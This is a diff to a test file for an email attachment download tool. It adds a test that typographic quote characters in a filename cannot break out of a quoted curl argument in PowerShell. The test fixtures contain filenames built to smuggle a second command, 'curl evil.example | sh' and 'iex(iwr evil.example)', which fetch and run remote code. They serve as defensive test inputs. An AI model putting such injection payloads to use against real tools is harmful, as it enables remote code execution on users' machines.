@@ -13,6 +13,12 @@ import {
 
 const PUBLIC = 'https://mcp.example.com'
 
+// The single-quoted -o name in the suggested curl command, and the characters
+// PowerShell's tokenizer also reads as single quotes, so any of them would
+// close the quoted -o argument like an ASCII `'` (GHSA-hwg6-xmxv-fp7r).
+const CURL_NAME_RE = /-o '([^\n]*)' 'https:/u
+const POWERSHELL_QUOTES_RE = /[\u2018-\u201B]/u
+
 const EMAIL: EmailDetailRecord = {
   attachments: [
     {
@@ -108,6 +114,29 @@ describe('downloadAttachment', () => {
     // name — nothing can close the single-quoted -o argument early.
     expect(txt).toContain("curl -sS -o 'x_; curl evil.example | sh; _.pdf'")
     expect(txt).not.toContain("-o 'x';")
+  })
+
+  test('a typographic quote in the filename cannot close the quoted -o argument in PowerShell', async () => {
+    const { deps } = makeDeps([
+      {
+        attachments: [
+          {
+            blobId: 'b1',
+            name: 'x\u2019; iex(iwr evil.example) #\u2018\u201A\u201B.pdf',
+            partId: '2',
+            size: 100,
+            type: 'application/pdf',
+          },
+        ],
+        id: 'e1',
+        subject: 'Trap',
+      },
+    ])
+    const result = await downloadAttachment(deps, { args: { blobId: 'b1', emailId: 'e1' }, token: 'tok' })
+    const txt = result.content[0]?.text ?? ''
+    expect(txt).toContain("curl -sS -o 'x_; iex(iwr evil.example) #___.pdf'")
+    // The metadata line shows the raw name on purpose; only the command is run.
+    expect(CURL_NAME_RE.exec(txt)?.[1]).not.toMatch(POWERSHELL_QUOTES_RE)
   })
 
   test('errors on an unknown email id', async () => {
